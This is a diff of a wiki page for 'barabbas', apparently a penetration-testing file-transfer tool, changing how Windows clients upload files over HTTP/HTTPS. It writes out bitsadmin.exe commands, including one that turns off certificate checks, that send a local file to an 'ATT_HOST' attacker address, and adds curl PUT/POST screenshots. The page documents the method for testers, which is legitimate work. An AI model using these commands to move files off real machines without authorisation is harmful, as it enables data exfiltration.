@@ -23,7 +23,6 @@ TESTED ON: Windows 10 (22H2); Windows Server 2022 (21H2)
     * restart web server (barabbas)
   * when uploading via HTTPS, copy target file to (current) user directory
     * may result with an error, otherwise
-  * orders of magnitude slower than its PowerShell counterpart (`Start-BitsTransfer`; not further analyzed)
 
 ### (HTTP/HTTPS)
 
@@ -37,7 +36,7 @@ TESTED ON: Windows 10 (22H2); Windows Server 2022 (21H2)
 set ATT_HOST=192.168.5.11
 set ATT_PORT=80
 set ATT_PATH=/
-set LFILE=testfile_10KB
+set LFILE=testfile_200MB
 set BITS_JOB=test
 ```
 
@@ -46,7 +45,7 @@ set BITS_JOB=test
 **3. [CLIENT] upload file**
 
 ```
-bitsadmin.exe /transfer %BITS_JOB% /upload http://%ATT_HOST%/%LFILE% %CD%\%LFILE%
+bitsadmin.exe /transfer %BITS_JOB% /upload /priority FOREGROUND http://%ATT_HOST%/%LFILE% %CD%\%LFILE%
 certutil.exe -hashfile %CD%\%LFILE% MD5
 ```
 
@@ -82,7 +81,7 @@ certutil.exe -hashfile %CD%\%LFILE% MD5
 set ATT_HOST=192.168.5.11
 set ATT_PORT=80
 set ATT_PATH=/
-set LFILE=testfile_10KB
+set LFILE=testfile_200MB
 set BITS_JOB=test
 ```
 
@@ -92,6 +91,7 @@ set BITS_JOB=test
 
 ```
 bitsadmin.exe /create /upload %BITS_JOB%
+bitsadmin.exe /setpriority %BITS_JOB% FOREGROUND
 bitsadmin.exe /SetSecurityFlags %BITS_JOB% 30
 bitsadmin.exe /addfile %BITS_JOB% https://%ATT_HOST%/%LFILE% %CD%\%LFILE%
 bitsadmin.exe /resume %BITS_JOB%
@@ -144,13 +144,13 @@ certutil.exe -hashfile %CD%\%LFILE% MD5
 
 <p align="center">
   <kbd>
-    <img src="https://github.com/lighthouseitsecurity/barabbas/wiki/images/client/win/ul/cmd/barabbas_-_client_-_win_-_ul_-_cmd_-_curl_-_1-2.jpg">
+    <img src="https://github.com/lighthouseitsecurity/barabbas/wiki/images/client/win/ul/cmd/barabbas_-_client_-_win_-_ul_-_cmd_-_curl_-_put_-_1-2.jpg">
   </kbd>
 </p>
 
 <p align="center">
   <kbd>
-    <img src="https://github.com/lighthouseitsecurity/barabbas/wiki/images/client/win/ul/cmd/barabbas_-_client_-_win_-_ul_-_cmd_-_curl_-_2-2.jpg">
+    <img src="https://github.com/lighthouseitsecurity/barabbas/wiki/images/client/win/ul/cmd/barabbas_-_client_-_win_-_ul_-_cmd_-_curl_-_put_-_2-2.jpg">
   </kbd>
 </p>
 
@@ -179,3 +179,16 @@ certutil.exe -hashfile %CD%\%LFILE% MD5
 ```
 
 **NOTE**: if using HTTPS, replace `http` with `https`
+
+
+<p align="center">
+  <kbd>
+    <img src="https://github.com/lighthouseitsecurity/barabbas/wiki/images/client/win/ul/cmd/barabbas_-_client_-_win_-_ul_-_cmd_-_curl_-_post_-_1-2.jpg">
+  </kbd>
+</p>
+
+<p align="center">
+  <kbd>
+    <img src="https://github.com/lighthouseitsecurity/barabbas/wiki/images/client/win/ul/cmd/barabbas_-_client_-_win_-_ul_-_cmd_-_curl_-_post_-_2-2.jpg">
+  </kbd>
+</p>
